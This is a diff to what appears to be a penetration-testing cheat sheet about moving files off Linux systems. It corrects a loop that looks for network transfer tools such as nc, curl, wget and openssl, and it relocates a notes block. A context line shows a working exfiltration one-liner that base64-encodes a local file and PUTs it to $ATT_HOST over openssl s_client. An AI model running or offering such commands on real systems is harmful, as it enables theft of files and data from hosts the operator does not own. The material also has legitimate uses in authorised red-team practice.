@@ -12,7 +12,7 @@
 **(identify supported options - Linux - file upload - terminal)**
 
 ```
-tools=("bash" "curl" "nc" "nc.traditional" "nmap" "openssl" "*telnet" "wget"); echo '[*] teminal - file upload - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done
+tools=("bash" "curl" "nc" "nc.traditional" "nmap" "openssl" "*telnet" "wget"); echo '[*] teminal - file upload - available options'; for tool in ${tools[@]}; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done
 ```
 
 ## `bash` (HTTP)
@@ -345,15 +345,15 @@ cat $PWD/$LFILE | base64 -w0 > $PWD/${LFILE}.b64;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; echo -ne "PUT $ATT_PATH${LFILE}.b64 HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\nConnection: close\r\nContent-Length: $(stat -c '%s' ${LFILE}.b64)\r\n\r\n$(<${LFILE}.b64)" | openssl s_client -quiet -connect $ATT_HOST:$ATT_PORT; rm $PWD/${LFILE}.b64;
 ```
 
+**NOTES**:
+  * works with self-signed X.509 certificates
+  * upon upload, an error will appear in stdout, which can be ignored (i.e. file successfully uploaded)
+
 **5. [SERVER] base64-decode file**
 
 ```
 export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm $PWD/${LFILE}.b64; echo "[*] LOCAL MD5 (SERVER): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)";
 ```
-
-**NOTES**:
-  * works with self-signed X.509 certificates
-  * upon upload, an error will appear in stdout, which can be ignored (i.e. file successfully uploaded)
 
 <p align="center">
   <kbd>
